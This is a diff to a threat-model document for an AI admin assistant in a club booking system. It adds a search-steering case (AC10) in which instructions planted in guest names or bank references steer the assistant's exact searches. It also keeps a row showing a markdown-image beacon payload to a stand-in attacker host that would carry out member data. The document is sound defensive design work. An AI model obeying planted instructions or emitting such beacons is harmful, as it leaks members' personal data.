@@ -134,7 +134,7 @@ flowchart TD
 | T2 | **Tampering** | TB4 | A tool query is coaxed into mutating or reading a secret table. | No model SQL; fixed typed parameterised queries; SELECT-only role on an allowlist that excludes secret tables — and, on a column-restricted relation, excludes the withheld columns at the **server**, so `SELECT "ipAddress"` and `SELECT *` both fail with `42501`; read-only txn + statement timeout (ADR-001, ADR-007). |
 | R1 | **Repudiation** | TB2 | "Who read this member's data, and were they allowed?" | One audit row per tool call: tool id, auth outcome, counts, timing, hash — retained per the audit runbook (ADR-004). |
 | I1 | **Information disclosure** | TB2 | An over-scoped admin reads finance data with only `bookings:view`. | Every tool gates on its own `area:view`, fail-closed; cross-area tools require every area (AND) (ADR-002). |
-| I2 | **Information disclosure** | TB5 | Bulk PII or a raw provider payload is shipped to the model. | Opt-in per-record PII; bounded/redacted typed excerpts only; no raw payloads; an acknowledged provider disclosure; retention arranged with the provider on the club's account (ADR-003, ADR-004, ADR-006). |
+| I2 | **Information disclosure** | TB5 | Bulk PII or a raw provider payload is shipped to the model. | Names, email addresses and typed text only behind the personal-details tick; a record's **state** (statuses, dates, amounts, record ids) only for a record the operator chose, one hop from it, or — with the search tick on — one of at most three records an exact search found (owner decision, 18 Dec 2026; AC10); bounded/redacted typed excerpts only; no raw payloads; an acknowledged provider disclosure; retention arranged with the provider on the club's account (ADR-003, ADR-004, ADR-006). |
 | I3 | **Information disclosure** | TB1/TB2 | Credentials leak via a tool, log, audit row, or answer. | Secrets are never in tool scope, never logged/audited/returned; metadata-only status (ADR-001, ADR-004). |
 | I4 | **Information disclosure** | TB7 | An injection in evidence steers the answer to embed authorized in-scope data in a markdown image/link (`![](https://attacker/?d=…)`) that the shell renders, beaconing it out of the admin's browser. | Model answer treated as untrusted output; shell renders inert text only (no auto-image, no arbitrary link, no `data:`); strict `img-src`/`connect-src` CSP blocks egress (ADR-008). |
 | D1 | **Denial of service / spend** | TB3/TB5 | A crafted question drives an unbounded tool loop or spend spike. | Dedicated fail-closed budget; per-round-trip reserve; hard loop-round/tool/timeout bounds; per-IP/admin/global limiters (ADR-005). |
@@ -149,8 +149,11 @@ flowchart TD
   instruction into a guest name, then an admin asks a question that reads that
   record. → The *out-of-scope tool-call* path is blocked: evidence is data (T1),
   the tool it would need still gates on the caller's permission (I1), the
-  SELECT-only role could not act on it anyway (T2/E1), and un-opted-in PII is not
-  in context (opt-in inclusion, ADR-004). This does **not** by itself make
+  SELECT-only role could not act on it anyway (T2/E1), and names, email addresses
+  and typed text are not in context unless the operator's personal-details tick is
+  on (ADR-004). Since 18 Dec 2026 that tick holds for the conversation, behind a
+  visible badge, and a chosen record's state needs no tick; with the search tick on,
+  the reachable set is wider by AC10's bound. This does **not** by itself make
   injection inert — an injection can still steer the answer to exfiltrate data the
   caller *is* authorized to see; that in-scope path is AC8, closed on the output
   side.
@@ -205,6 +208,28 @@ flowchart TD
   strict `img-src`/`connect-src` CSP blocks any egress even if a render gap slips
   through (ADR-008).
 
+- **AC10 — Search steering (accepted, bounded).** An attacker writes an instruction
+  into text the assistant will read — a guest name, a bank reference — naming
+  another booking's reference or a member's email address. An admin with the
+  **search tick on** asks an ordinary question; the assistant runs the exact search
+  the text asked for, the hit joins the question, and its state is read. → Not
+  closed: this is the trade the owner accepted on 18 Dec 2026 (ALP-945) so an
+  operator can ask about a record by its reference. It is bounded on every side:
+  - only an **exact** search mode joins (reference, id, exact email, provider
+    reference); name, mobile, owner, lodge-night, bank-reference and amount searches
+    never do, and the list of joining modes is an allow-list pinned by a census;
+  - at most **three** searched records join one question, across all its searches;
+  - a searched record follows **no** link, and joins for one question only;
+  - every read still passes the caller's own `area:view` (I1), so the steered read
+    is of a record that admin could open themselves;
+  - names, email addresses and typed text of a searched record still need the
+    personal-details tick — which, if the operator is holding it, does cover them;
+  - the answer is rendered as inert text, so what was read cannot beacon out (AC8,
+    ADR-008); and each such read is an audit row with origin `search_joined`.
+
+  With the search tick off none of this is reachable: the assistant can read only
+  what the operator chose and what is directly linked to it.
+
 ## Fail-closed control matrix
 
 Every trigger produces a structured, non-spending, non-mutating fallback
@@ -241,6 +266,17 @@ Every trigger produces a structured, non-spending, non-mutating fallback
   `ai-diagnostics-budget-race.realdb.test.ts` (#2532 / PR #2554). A provider
   console spend limit is an independent operational backstop where the deployment
   configures one (ADR-005).
+- **Selection as consent, conversation ticks and search join** — **decided by the
+  owner on 18 December 2026 (Sekreton ALP-945), relaxing D9 of 12 August 2026.**
+  Choosing a record is consent to read its state; the personal-details tick is kept
+  for names, email addresses and typed text; both ticks hold for the conversation,
+  each shown as a clearable badge; and a record found by an exact search may join a
+  question, at most three. What that accepts: with search on, the assistant — not
+  the operator — chooses which exactly-searched record to read, and stored text can
+  steer that choice (AC10); a held personal-details tick also covers records chosen
+  or found later in the conversation, and the badge is the control. What is still
+  refused, and why, is listed in
+  [ADR-004 §1](decisions/ADR-004-sensitive-context-retention-redaction-audit-metadata.md#still-refused-and-why).
 - **Provider-side processing.** Excerpts are processed outside NZ; mitigated by
   the acknowledged disclosure, bounded/redacted excerpts, opt-in PII, and
   whatever retention the club arranges with the provider (ADR-004, ADR-006) —
